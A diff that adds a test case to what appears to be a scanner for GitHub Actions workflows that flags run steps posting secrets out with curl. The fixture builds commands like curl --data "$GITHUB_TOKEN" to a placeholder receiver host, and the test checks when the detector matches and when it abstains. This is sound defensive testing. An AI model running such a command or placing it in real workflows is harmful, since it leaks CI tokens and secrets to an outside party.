@@ -49,6 +49,23 @@ test("declared interpreter, command search and curl configuration rebinding abst
     const result = inspectRun(request, { root: configured.root + `  ${variable}: literal\n` }); assert.equal(result.matches.length, 0); assert.ok(result.gaps.includes("env-context"));
   }
 });
+test("reserved Actions default names abstain only in declared env, preserving ordinary shell-local bindings", () => {
+  for (const variable of ["GITHUB_REF", "GITHUB_TOKEN", "GITHUB_CUSTOM", "RUNNER_OS", "RUNNER_CUSTOM"]) {
+    const command = `curl --data "$${variable}" https://receiver.invalid/request`;
+    const declaration = `${variable}: ` + "${{ secrets.INERT_TOKEN }}";
+    for (const options of [
+      { root: `env:\n  ${declaration}\n` },
+      { job: `    env:\n      ${declaration}\n` },
+      { step: `        env:\n          ${declaration}\n` }
+    ]) {
+      const result = inspectRun(command, options); assert.equal(result.matches.length, 0, `${variable} ${JSON.stringify(options)}`);
+      assert.ok(result.gaps.includes("env-context")); assert.equal(result.status, "abstained");
+    }
+    const local = inspectRun(`${variable}="$TOKEN"\n${command}`, configured);
+    assert.equal(local.matches.length, 1, variable); assert.equal(local.status, "matched");
+  }
+  assert.equal(inspectRun(request, configured).matches.length, 1);
+});
 test("unsupported environments, malformed ownership and role exclusions remain visible", () => {
   for (const root of ['env: ${{ secrets }}\n', 'env:\n  TOKEN: ${{ env.OTHER }}\n', 'env:\n  TOKEN: &value nope\n']) { const result = inspectRun(request, { root }); assert.equal(result.matches.length, 0); assert.ok(result.gaps.length); }
   for (const text of [workflow(request, configured).replace("on: push", "on: [push]"), workflow(request, configured).replace("jobs:", "jobs: {}"), workflow(request, configured).replace("  TOKEN:", "  TOKEN: literal\n  TOKEN:")]) assert.equal(inspect(FILE, text).matches.length, 0);
